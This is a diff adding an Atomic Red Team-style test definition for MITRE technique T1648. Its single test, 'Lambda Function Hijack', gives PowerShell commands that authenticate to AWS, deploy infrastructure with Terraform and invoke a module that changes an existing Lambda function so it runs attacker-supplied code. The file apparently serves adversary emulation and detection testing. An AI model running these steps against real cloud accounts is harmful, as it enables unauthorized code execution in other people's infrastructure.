@@ -1,0 +1,13 @@
+{
+  "ID": "T1648",
+  "Title": "Serverless Execution",
+  "Description": "Adversaries abuse serverless compute services, such as AWS Lambda functions, to execute arbitrary code in a cloud environment.",
+  "atomic_tests": [
+    {
+      "title": "Lambda Function Hijack",
+      "auto_generated_guid": "87a4a141-c2bb-49d1-a604-8679082d8b91",
+      "description": "Deploys infrastructure via Terraform and modifies an existing AWS Lambda function to execute arbitrary attacker-supplied code.",
+      "command": "Import-Module \"PathToAtomicsFolder/T1648/src/T1648-1/LambdaAttack.ps1\" -Force\n$access_key = \"#{access_key}\"\n$secret_key = \"#{secret_key}\"\n$session_token = \"#{session_token}\"\n$aws_profile = \"#{profile}\"\n$region = \"#{region}\"\nSet-AWSAuthentication -AccessKey $access_key -SecretKey $secret_key -SessionToken $session_token -AWSProfile $aws_profile -AWSRegion $region\nInvoke-Terraform -TerraformCommand init -TerraformDirectory \"PathToAtomicsFolder/T1648/src/T1648-1\"\nInvoke-Terraform -TerraformCommand apply -TerraformDirectory \"PathToAtomicsFolder/T1648/src/T1648-1\" -TerraformVariables @(\"profile=T1648-1\", \"region=$region\")\nInvoke-LambdaAttack -AWSProfile \"T1648-1\" -AWSRegion $region\n"
+    }
+  ]
+}
